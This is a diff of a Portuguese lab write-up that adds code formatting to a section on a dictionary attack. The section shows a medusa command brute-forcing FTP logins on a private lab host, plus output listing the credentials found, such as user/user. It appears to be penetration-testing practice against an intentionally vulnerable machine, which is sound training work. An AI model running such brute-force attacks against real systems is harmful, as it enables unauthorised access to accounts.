@@ -140,10 +140,11 @@ ftp> quit\
 221 Goodbye.\
 
 ### Ataque de Dicionário com medusa
-
+```bash
 Comando: medusa -h 192.168.56.102 -U /home/tokimara/users.txt -P /home/tokimara/pass.txt -M ftp -t 6 > saida-teste-medusa.txt
 cat saida-teste-medusa.txt | grep "ACCOUNT F"\
-
+```
+\
 2026-12-11 11:23:43 ACCOUNT FOUND: [ftp] Host: 192.168.56.102 User: anonymous Password: msfadmin [SUCCESS]\
 2026-12-11 11:23:43 ACCOUNT FOUND: [ftp] Host: 192.168.56.102 User: anonymous Password: root [SUCCESS]\
 2026-12-11 11:23:43 ACCOUNT FOUND: [ftp] Host: 192.168.56.102 User: user Password: user [SUCCESS]\
